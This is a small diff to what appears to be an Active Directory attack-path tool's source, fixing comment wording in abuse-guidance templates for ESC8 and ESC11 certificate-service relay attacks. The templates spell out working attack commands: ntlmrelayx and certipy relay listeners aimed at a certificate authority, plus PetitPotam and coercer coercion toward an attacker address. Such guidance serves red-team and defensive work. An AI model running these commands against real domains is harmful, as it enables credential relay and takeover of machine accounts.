@@ -1486,7 +1486,7 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS Web Enrollment)",
     summary: "A CA in NTAuth accepts NTLM on web enrollment without EPA (ESC8) and the target can enroll in an authentication template there. Relaying the target's machine account yields a certificate for the target.",
     linuxAbuse: ({ tgtName }) =>
-      `# Terminal 1: Start ADCS relay listener targeting CA '${stripDomain(tgtName)}' web enrollment\n` +
+      `# Terminal 1: Start ADCS relay listener targeting the CA's web enrollment\n` +
       `impacket-ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <Machine|DomainController>\n` +
       `# Terminal 2: Coerce the target toward your relay\n` +
       `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}\n` +
@@ -1505,7 +1505,7 @@ coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
     mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS RPC Enrollment)",
     summary: "A CA in NTAuth accepts unencrypted RPC enrollment (ESC11) and the target can enroll in an authentication template there. Relaying the target's machine account over MS-ICPR yields a certificate for it.",
     linuxAbuse: ({ tgtName }) =>
-      `# Terminal 1: Start RPC relay targeting CA '${stripDomain(tgtName)}'\n` +
+      `# Terminal 1: Start RPC relay targeting the CA\n` +
       `certipy relay -target rpc://<ca_host> -ca '<CA name>' -template <Machine|DomainController>\n` +
       `# Terminal 2: Coerce the target toward your relay\n` +
       `PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}`,
